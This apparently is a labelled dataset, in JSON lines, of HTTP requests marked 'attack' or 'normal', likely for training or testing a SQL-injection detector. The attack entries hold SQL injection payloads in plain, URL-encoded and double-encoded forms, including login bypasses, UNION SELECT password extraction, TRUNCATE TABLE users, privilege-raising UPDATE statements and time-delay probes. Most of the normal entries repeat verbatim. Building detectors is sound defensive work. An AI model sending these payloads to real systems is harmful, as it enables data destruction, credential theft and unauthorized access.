+{"label": "attack", "request": "POST /search q=' OR 0x31=0x31 --"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR 0x31=0x31 --"}
+{"label": "attack", "request": "GET /search?q=%27+OR+0x31%3D0x31+--"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%200x31%3D0x31%20--"}
+{"label": "attack", "request": "GET /search?q='; TRUNCATE TABLE users --"}
+{"label": "attack", "request": "GET /?q='; TRUNCATE TABLE users --"}
+{"label": "attack", "request": "GET /api/v1/search?query='; TRUNCATE TABLE users --"}
+{"label": "attack", "request": "POST /search q='; TRUNCATE TABLE users --"}
+{"label": "attack", "request": "POST /login username=admin&password='; TRUNCATE TABLE users --"}
+{"label": "attack", "request": "GET /search?q=%27%3B+TRUNCATE+TABLE+users+--"}
+{"label": "attack", "request": "GET /search?q=%27%3B%20TRUNCATE%20TABLE%20users%20--"}
+{"label": "attack", "request": "GET /search?q='; UPDATE users SET role='admin' --"}
+{"label": "attack", "request": "GET /?q='; UPDATE users SET role='admin' --"}
+{"label": "attack", "request": "GET /api/v1/search?query='; UPDATE users SET role='admin' --"}
+{"label": "attack", "request": "POST /search q='; UPDATE users SET role='admin' --"}
+{"label": "attack", "request": "POST /login username=admin&password='; UPDATE users SET role='admin' --"}
+{"label": "attack", "request": "GET /search?q=%27%3B+UPDATE+users+SET+role%3D%27admin%27+--"}
+{"label": "attack", "request": "GET /search?q=%27%3B%20UPDATE%20users%20SET%20role%3D%27admin%27%20--"}
+{"label": "attack", "request": "GET /search?q=' AND BENCHMARK(5000000,MD5(1)) --"}
+{"label": "attack", "request": "GET /?q=' AND BENCHMARK(5000000,MD5(1)) --"}
+{"label": "attack", "request": "GET /api/v1/search?query=' AND BENCHMARK(5000000,MD5(1)) --"}
+{"label": "attack", "request": "POST /search q=' AND BENCHMARK(5000000,MD5(1)) --"}
+{"label": "attack", "request": "POST /login username=admin&password=' AND BENCHMARK(5000000,MD5(1)) --"}
+{"label": "attack", "request": "GET /search?q=%27+AND+BENCHMARK%285000000%2CMD5%281%29%29+--"}
+{"label": "attack", "request": "GET /search?q=%27%20AND%20BENCHMARK%285000000%2CMD5%281%29%29%20--"}
+{"label": "attack", "request": "GET /search?q=' WAITFOR DELAY '00:00:05' --"}
+{"label": "attack", "request": "GET /?q=' WAITFOR DELAY '00:00:05' --"}
+{"label": "attack", "request": "GET /api/v1/search?query=' WAITFOR DELAY '00:00:05' --"}
+{"label": "attack", "request": "POST /search q=' WAITFOR DELAY '00:00:05' --"}
+{"label": "attack", "request": "POST /login username=admin&password=' WAITFOR DELAY '00:00:05' --"}
+{"label": "attack", "request": "GET /search?q=%27+WAITFOR+DELAY+%2700%3A00%3A05%27+--"}
+{"label": "attack", "request": "GET /search?q=%27%20WAITFOR%20DELAY%20%2700%3A00%3A05%27%20--"}
+{"label": "attack", "request": "GET /search?q=' OR TRUE --"}
+{"label": "attack", "request": "GET /?q=' OR TRUE --"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR TRUE --"}
+{"label": "attack", "request": "POST /search q=' OR TRUE --"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR TRUE --"}
+{"label": "attack", "request": "GET /search?q=%27+OR+TRUE+--"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%20TRUE%20--"}
+{"label": "attack", "request": "GET /search?q=' OR 1 LIKE 1 --"}
+{"label": "attack", "request": "GET /?q=' OR 1 LIKE 1 --"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR 1 LIKE 1 --"}
+{"label": "attack", "request": "POST /search q=' OR 1 LIKE 1 --"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR 1 LIKE 1 --"}
+{"label": "attack", "request": "GET /search?q=%27+OR+1+LIKE+1+--"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%201%20LIKE%201%20--"}
+{"label": "attack", "request": "GET /search?q=' AND (SELECT 1 FROM users)=1 --"}
+{"label": "attack", "request": "GET /?q=' AND (SELECT 1 FROM users)=1 --"}
+{"label": "attack", "request": "GET /api/v1/search?query=' AND (SELECT 1 FROM users)=1 --"}
+{"label": "attack", "request": "POST /search q=' AND (SELECT 1 FROM users)=1 --"}
+{"label": "attack", "request": "POST /login username=admin&password=' AND (SELECT 1 FROM users)=1 --"}
+{"label": "attack", "request": "GET /search?q=%27+AND+%28SELECT+1+FROM+users%29%3D1+--"}
+{"label": "attack", "request": "GET /search?q=%27%20AND%20%28SELECT%201%20FROM%20users%29%3D1%20--"}
+{"label": "attack", "request": "GET /?q=1%27%20OR%20%271%27%3D%271"}
+{"label": "attack", "request": "GET /api/v1/search?query=1%27%20OR%20%271%27%3D%271"}
+{"label": "attack", "request": "POST /search q=1%27%20OR%20%271%27%3D%271"}
+{"label": "attack", "request": "POST /login username=admin&password=1%27%20OR%20%271%27%3D%271"}
+{"label": "attack", "request": "GET /search?q=1%2527%2520OR%2520%25271%2527%253D%25271"}
+{"label": "attack", "request": "GET /?q=%27%20UNION%20SELECT%20password%20FROM%20users%20--"}
+{"label": "attack", "request": "GET /api/v1/search?query=%27%20UNION%20SELECT%20password%20FROM%20users%20--"}
+{"label": "attack", "request": "POST /search q=%27%20UNION%20SELECT%20password%20FROM%20users%20--"}
+{"label": "attack", "request": "POST /login username=admin&password=%27%20UNION%20SELECT%20password%20FROM%20users%20--"}
+{"label": "attack", "request": "GET /search?q=%2527%2520UNION%2520SELECT%2520password%2520FROM%2520users%2520--"}
+{"label": "attack", "request": "GET /search?q=1' OR '1'='1' --"}
+{"label": "attack", "request": "GET /?q=1' OR '1'='1' --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR '1'='1' --"}
+{"label": "attack", "request": "POST /search q=1' OR '1'='1' --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR '1'='1' --"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+%271%27%3D%271%27+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%20%271%27%3D%271%27%20--"}
+{"label": "attack", "request": "GET /search?q=1' OR '1'='1'#"}
+{"label": "attack", "request": "GET /?q=1' OR '1'='1'#"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR '1'='1'#"}
+{"label": "attack", "request": "POST /search q=1' OR '1'='1'#"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR '1'='1'#"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+%271%27%3D%271%27%23"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%20%271%27%3D%271%27%23"}
+{"label": "attack", "request": "GET /search?q=1' OR '1'='1'/*"}
+{"label": "attack", "request": "GET /?q=1' OR '1'='1'/*"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR '1'='1'/*"}
+{"label": "attack", "request": "POST /search q=1' OR '1'='1'/*"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR '1'='1'/*"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+%271%27%3D%271%27%2F%2A"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%20%271%27%3D%271%27%2F%2A"}
+{"label": "attack", "request": "GET /search?q=1' OR 1=1--"}
+{"label": "attack", "request": "GET /?q=1' OR 1=1--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 1=1--"}
+{"label": "attack", "request": "POST /search q=1' OR 1=1--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 1=1--"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+1%3D1--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%201%3D1--"}
+{"label": "attack", "request": "GET /search?q=1' OR 1=1#"}
+{"label": "attack", "request": "GET /?q=1' OR 1=1#"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 1=1#"}
+{"label": "attack", "request": "POST /search q=1' OR 1=1#"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 1=1#"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+1%3D1%23"}
+{"label": "attack", "request": "GET /search?q=1' OR 1=1/*"}
+{"label": "attack", "request": "GET /?q=1' OR 1=1/*"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 1=1/*"}
+{"label": "attack", "request": "POST /search q=1' OR 1=1/*"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 1=1/*"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+1%3D1%2F%2A"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%201%3D1%2F%2A"}
+{"label": "attack", "request": "GET /search?q=1' OR 1=1;--"}
+{"label": "attack", "request": "GET /?q=1' OR 1=1;--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 1=1;--"}
+{"label": "attack", "request": "POST /search q=1' OR 1=1;--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 1=1;--"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+1%3D1%3B--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%201%3D1%3B--"}
+{"label": "attack", "request": "GET /search?q=1' OR 1=1-- -"}
+{"label": "attack", "request": "GET /?q=1' OR 1=1-- -"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 1=1-- -"}
+{"label": "attack", "request": "POST /search q=1' OR 1=1-- -"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 1=1-- -"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+1%3D1--+-"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%201%3D1--%20-"}
+{"label": "attack", "request": "GET /search?q=1' and 1=1--"}
+{"label": "attack", "request": "GET /?q=1' and 1=1--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' and 1=1--"}
+{"label": "attack", "request": "POST /search q=1' and 1=1--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' and 1=1--"}
+{"label": "attack", "request": "GET /search?q=1%27+and+1%3D1--"}
+{"label": "attack", "request": "GET /search?q=1%27%20and%201%3D1--"}
+{"label": "attack", "request": "GET /search?q=1' or 1=1--"}
+{"label": "attack", "request": "GET /?q=1' or 1=1--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' or 1=1--"}
+{"label": "attack", "request": "POST /search q=1' or 1=1--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' or 1=1--"}
+{"label": "attack", "request": "GET /search?q=1%27+or+1%3D1--"}
+{"label": "attack", "request": "GET /search?q=1%27%20or%201%3D1--"}
+{"label": "attack", "request": "GET /search?q=1'||'1'='1"}
+{"label": "attack", "request": "GET /?q=1'||'1'='1"}
+{"label": "attack", "request": "GET /api/v1/search?query=1'||'1'='1"}
+{"label": "attack", "request": "POST /search q=1'||'1'='1"}
+{"label": "attack", "request": "POST /login username=admin&password=1'||'1'='1"}
+{"label": "attack", "request": "GET /search?q=1%27%7C%7C%271%27%3D%271"}
+{"label": "attack", "request": "GET /search?q=1' && '1'='1"}
+{"label": "attack", "request": "GET /?q=1' && '1'='1"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' && '1'='1"}
+{"label": "attack", "request": "POST /search q=1' && '1'='1"}
+{"label": "attack", "request": "POST /login username=admin&password=1' && '1'='1"}
+{"label": "attack", "request": "GET /search?q=1%27+%26%26+%271%27%3D%271"}
+{"label": "attack", "request": "GET /search?q=1%27%20%26%26%20%271%27%3D%271"}
+{"label": "attack", "request": "GET /search?q=1' OR '1' = '1"}
+{"label": "attack", "request": "GET /?q=1' OR '1' = '1"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR '1' = '1"}
+{"label": "attack", "request": "POST /search q=1' OR '1' = '1"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR '1' = '1"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+%271%27+%3D+%271"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%20%271%27%20%3D%20%271"}
+{"label": "normal", "request": "GET /search?q=ai-only-warmup-1-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=ai-only-warmup-20-안전한-검색"}
+{"label": "normal", "request": "GET /login"}
+{"label": "normal", "request": "GET /login?next=%2Fdashboard"}
+{"label": "normal", "request": "GET /login?returnTo=%2Fprofile"}
+{"label": "normal", "request": "GET /signin"}
+{"label": "normal", "request": "GET /profile"}
+{"label": "normal", "request": "GET /account"}
+{"label": "normal", "request": "GET /search"}
+{"label": "normal", "request": "GET /health"}
+{"label": "normal", "request": "GET /"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%20or%202"}
+{"label": "normal", "request": "GET /?q=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%3D1%20math"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202&page=2"}
+{"label": "normal", "request": "GET /search?q=one%20or%20two"}
+{"label": "normal", "request": "GET /search?q=Math%3A%201%20OR%202"}
+{"label": "normal", "request": "GET /search?q=the%20answer%20is%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202%20logic%20example"}
+{"label": "normal", "request": "GET /search?q=1%20%3D%201%20is%20true"}
+{"label": "normal", "request": "GET /search?q=1+%3D+1+is+true"}
+{"label": "normal", "request": "GET /search?q=a%20AND%20b"}
+{"label": "normal", "request": "GET /search?q=a%20OR%20b"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20or%202"}
+{"label": "normal", "request": "GET /search?q=1+OR+2"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /login"}
+{"label": "normal", "request": "GET /login?next=%2Fdashboard"}
+{"label": "normal", "request": "GET /login?returnTo=%2Fprofile"}
+{"label": "normal", "request": "GET /signin"}
+{"label": "normal", "request": "GET /profile"}
+{"label": "normal", "request": "GET /account"}
+{"label": "normal", "request": "GET /search"}
+{"label": "normal", "request": "GET /health"}
+{"label": "normal", "request": "GET /"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%20or%202"}
+{"label": "normal", "request": "GET /?q=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%3D1%20math"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202&page=2"}
+{"label": "normal", "request": "GET /search?q=one%20or%20two"}
+{"label": "normal", "request": "GET /search?q=Math%3A%201%20OR%202"}
+{"label": "normal", "request": "GET /search?q=the%20answer%20is%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202%20logic%20example"}
+{"label": "normal", "request": "GET /search?q=1%20%3D%201%20is%20true"}
+{"label": "normal", "request": "GET /search?q=1+%3D+1+is+true"}
+{"label": "normal", "request": "GET /search?q=a%20AND%20b"}
+{"label": "normal", "request": "GET /search?q=a%20OR%20b"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20or%202"}
+{"label": "normal", "request": "GET /search?q=1+OR+2"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /login"}
+{"label": "normal", "request": "GET /login?next=%2Fdashboard"}
+{"label": "normal", "request": "GET /login?returnTo=%2Fprofile"}
+{"label": "normal", "request": "GET /signin"}
+{"label": "normal", "request": "GET /profile"}
+{"label": "normal", "request": "GET /account"}
+{"label": "normal", "request": "GET /search"}
+{"label": "normal", "request": "GET /health"}
+{"label": "normal", "request": "GET /"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%20or%202"}
+{"label": "normal", "request": "GET /?q=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%3D1%20math"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202&page=2"}
+{"label": "normal", "request": "GET /search?q=one%20or%20two"}
+{"label": "normal", "request": "GET /search?q=Math%3A%201%20OR%202"}
+{"label": "normal", "request": "GET /search?q=the%20answer%20is%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202%20logic%20example"}
+{"label": "normal", "request": "GET /search?q=1%20%3D%201%20is%20true"}
+{"label": "normal", "request": "GET /search?q=1+%3D+1+is+true"}
+{"label": "normal", "request": "GET /search?q=a%20AND%20b"}
+{"label": "normal", "request": "GET /search?q=a%20OR%20b"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20or%202"}
+{"label": "normal", "request": "GET /search?q=1+OR+2"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /login"}
+{"label": "normal", "request": "GET /login?next=%2Fdashboard"}
+{"label": "normal", "request": "GET /login?returnTo=%2Fprofile"}
+{"label": "normal", "request": "GET /signin"}
+{"label": "normal", "request": "GET /profile"}
+{"label": "normal", "request": "GET /account"}
+{"label": "normal", "request": "GET /search"}
+{"label": "normal", "request": "GET /health"}
+{"label": "normal", "request": "GET /"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%20or%202"}
+{"label": "normal", "request": "GET /?q=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%3D1%20math"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202&page=2"}
+{"label": "normal", "request": "GET /search?q=one%20or%20two"}
+{"label": "normal", "request": "GET /search?q=Math%3A%201%20OR%202"}
+{"label": "normal", "request": "GET /search?q=the%20answer%20is%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202%20logic%20example"}
+{"label": "normal", "request": "GET /search?q=1%20%3D%201%20is%20true"}
+{"label": "normal", "request": "GET /search?q=1+%3D+1+is+true"}
+{"label": "normal", "request": "GET /search?q=a%20AND%20b"}
+{"label": "normal", "request": "GET /search?q=a%20OR%20b"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20or%202"}
+{"label": "normal", "request": "GET /search?q=1+OR+2"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /login"}
+{"label": "normal", "request": "GET /login?next=%2Fdashboard"}
+{"label": "normal", "request": "GET /login?returnTo=%2Fprofile"}
+{"label": "normal", "request": "GET /signin"}
+{"label": "normal", "request": "GET /profile"}
+{"label": "normal", "request": "GET /account"}
+{"label": "normal", "request": "GET /search"}
+{"label": "normal", "request": "GET /health"}
+{"label": "normal", "request": "GET /"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%20or%202"}
+{"label": "normal", "request": "GET /?q=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%3D1%20math"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202&page=2"}
+{"label": "normal", "request": "GET /search?q=one%20or%20two"}
+{"label": "normal", "request": "GET /search?q=Math%3A%201%20OR%202"}
+{"label": "normal", "request": "GET /search?q=the%20answer%20is%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202%20logic%20example"}
+{"label": "normal", "request": "GET /search?q=1%20%3D%201%20is%20true"}
+{"label": "normal", "request": "GET /search?q=1+%3D+1+is+true"}
+{"label": "normal", "request": "GET /search?q=a%20AND%20b"}
+{"label": "normal", "request": "GET /search?q=a%20OR%20b"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20or%202"}
+{"label": "normal", "request": "GET /search?q=1+OR+2"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /login"}
+{"label": "normal", "request": "GET /login?next=%2Fdashboard"}
+{"label": "normal", "request": "GET /login?returnTo=%2Fprofile"}
+{"label": "normal", "request": "GET /signin"}
+{"label": "normal", "request": "GET /profile"}
+{"label": "normal", "request": "GET /account"}
+{"label": "normal", "request": "GET /search"}
+{"label": "normal", "request": "GET /health"}
+{"label": "normal", "request": "GET /"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%20or%202"}
+{"label": "normal", "request": "GET /?q=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%3D1%20math"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202&page=2"}
+{"label": "normal", "request": "GET /search?q=one%20or%20two"}
+{"label": "normal", "request": "GET /search?q=Math%3A%201%20OR%202"}
+{"label": "normal", "request": "GET /search?q=the%20answer%20is%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202%20logic%20example"}
+{"label": "normal", "request": "GET /search?q=1%20%3D%201%20is%20true"}
+{"label": "normal", "request": "GET /search?q=1+%3D+1+is+true"}
+{"label": "normal", "request": "GET /search?q=a%20AND%20b"}
+{"label": "normal", "request": "GET /search?q=a%20OR%20b"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20or%202"}
+{"label": "normal", "request": "GET /search?q=1+OR+2"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /login"}
+{"label": "normal", "request": "GET /login?next=%2Fdashboard"}
+{"label": "normal", "request": "GET /login?returnTo=%2Fprofile"}
+{"label": "normal", "request": "GET /signin"}
+{"label": "normal", "request": "GET /profile"}
+{"label": "normal", "request": "GET /account"}
+{"label": "normal", "request": "GET /search"}
+{"label": "normal", "request": "GET /health"}
+{"label": "normal", "request": "GET /"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%20or%202"}
+{"label": "normal", "request": "GET /?q=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%3D1%20math"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202&page=2"}
+{"label": "normal", "request": "GET /search?q=one%20or%20two"}
+{"label": "normal", "request": "GET /search?q=Math%3A%201%20OR%202"}
+{"label": "normal", "request": "GET /search?q=the%20answer%20is%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202%20logic%20example"}
+{"label": "normal", "request": "GET /search?q=1%20%3D%201%20is%20true"}
+{"label": "normal", "request": "GET /search?q=1+%3D+1+is+true"}
+{"label": "normal", "request": "GET /search?q=a%20AND%20b"}
+{"label": "normal", "request": "GET /search?q=a%20OR%20b"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20or%202"}
+{"label": "normal", "request": "GET /search?q=1+OR+2"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /login"}
+{"label": "normal", "request": "GET /login?next=%2Fdashboard"}
+{"label": "normal", "request": "GET /login?returnTo=%2Fprofile"}
+{"label": "normal", "request": "GET /signin"}
+{"label": "normal", "request": "GET /profile"}
+{"label": "normal", "request": "GET /account"}
+{"label": "normal", "request": "GET /search"}
+{"label": "normal", "request": "GET /health"}
+{"label": "normal", "request": "GET /"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%20or%202"}
+{"label": "normal", "request": "GET /?q=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%3D1%20math"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202&page=2"}
+{"label": "normal", "request": "GET /search?q=one%20or%20two"}
+{"label": "normal", "request": "GET /search?q=Math%3A%201%20OR%202"}
+{"label": "normal", "request": "GET /search?q=the%20answer%20is%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202%20logic%20example"}
+{"label": "normal", "request": "GET /search?q=1%20%3D%201%20is%20true"}
+{"label": "normal", "request": "GET /search?q=1+%3D+1+is+true"}
+{"label": "normal", "request": "GET /search?q=a%20AND%20b"}
+{"label": "normal", "request": "GET /search?q=a%20OR%20b"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20or%202"}
+{"label": "normal", "request": "GET /search?q=1+OR+2"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /login"}
+{"label": "normal", "request": "GET /login?next=%2Fdashboard"}
+{"label": "normal", "request": "GET /login?returnTo=%2Fprofile"}
+{"label": "normal", "request": "GET /signin"}
+{"label": "normal", "request": "GET /profile"}
+{"label": "normal", "request": "GET /account"}
+{"label": "normal", "request": "GET /search"}
+{"label": "normal", "request": "GET /health"}
+{"label": "normal", "request": "GET /"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%20or%202"}
+{"label": "normal", "request": "GET /?q=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%3D1%20math"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202&page=2"}
+{"label": "normal", "request": "GET /search?q=one%20or%20two"}
+{"label": "normal", "request": "GET /search?q=Math%3A%201%20OR%202"}
+{"label": "normal", "request": "GET /search?q=the%20answer%20is%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202%20logic%20example"}
+{"label": "normal", "request": "GET /search?q=1%20%3D%201%20is%20true"}
+{"label": "normal", "request": "GET /search?q=1+%3D+1+is+true"}
+{"label": "normal", "request": "GET /search?q=a%20AND%20b"}
+{"label": "normal", "request": "GET /search?q=a%20OR%20b"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20or%202"}
+{"label": "normal", "request": "GET /search?q=1+OR+2"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /login"}
+{"label": "normal", "request": "GET /login?next=%2Fdashboard"}
+{"label": "normal", "request": "GET /login?returnTo=%2Fprofile"}
+{"label": "normal", "request": "GET /signin"}
+{"label": "normal", "request": "GET /profile"}
+{"label": "normal", "request": "GET /account"}
+{"label": "normal", "request": "GET /search"}
+{"label": "normal", "request": "GET /health"}
+{"label": "normal", "request": "GET /"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%20or%202"}
+{"label": "normal", "request": "GET /?q=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%3D1%20math"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202&page=2"}
+{"label": "normal", "request": "GET /search?q=one%20or%20two"}
+{"label": "normal", "request": "GET /search?q=Math%3A%201%20OR%202"}
+{"label": "normal", "request": "GET /search?q=the%20answer%20is%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202%20logic%20example"}
+{"label": "normal", "request": "GET /search?q=1%20%3D%201%20is%20true"}
+{"label": "normal", "request": "GET /search?q=1+%3D+1+is+true"}
+{"label": "normal", "request": "GET /search?q=a%20AND%20b"}
+{"label": "normal", "request": "GET /search?q=a%20OR%20b"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20OR%202"}
+{"label": "normal", "request": "GET /api/v1/search?query=1%20or%202"}
+{"label": "normal", "request": "GET /search?q=1+OR+2"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /login"}
